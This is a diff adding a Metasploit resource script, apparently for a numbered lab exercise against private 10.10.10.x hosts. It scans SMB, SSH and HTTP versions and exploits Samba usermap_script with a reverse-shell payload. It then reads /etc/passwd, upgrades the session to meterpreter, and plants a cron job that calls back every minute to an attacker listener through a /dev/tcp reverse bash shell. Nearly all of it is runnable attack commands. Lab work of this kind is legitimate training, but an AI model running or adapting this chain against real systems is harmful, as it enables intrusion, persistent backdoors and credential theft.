@@ -1,0 +1,47 @@
+spool /tmp/part4-msf.log
+setg RHOSTS 10.10.10.20
+setg LHOST 10.10.10.10
+setg LPORT 4444
+setg ExitOnSession false
+
+echo === 4.3 smb_version ===
+use auxiliary/scanner/smb/smb_version
+run
+echo === 4.3 ssh_version ===
+use auxiliary/scanner/ssh/ssh_version
+run
+echo === 4.3 http_version ===
+use auxiliary/scanner/http/http_version
+run
+
+echo === 4.4 foothold usermap_script ===
+use exploit/multi/samba/usermap_script
+set PAYLOAD cmd/unix/reverse
+set RPORT 445
+run
+sleep 25
+
+echo === 4.5 post exploitation ===
+sessions -l
+sessions -C "id; uname -a; head -20 /etc/passwd; netstat -ant | head -20"
+
+echo === 4.6 meterpreter upgrade ===
+sessions -u 1
+sleep 25
+sessions -l
+sessions -C "getuid; sysinfo"
+
+echo === 4.7 persistence and C2 ===
+use exploit/multi/handler
+set PAYLOAD cmd/unix/reverse_bash
+set LPORT 4445
+set ExitOnSession false
+exploit -j
+sleep 10
+sessions -C "crontab -l; (crontab -l 2>/dev/null; echo '* * * * * bash -i >& /dev/tcp/10.10.10.10/4445 0>&1') | crontab -"
+sleep 160
+echo === 4.7 the session that opened by itself ===
+sessions -l
+sessions -C "crontab -r; crontab -l"
+spool off
+exit
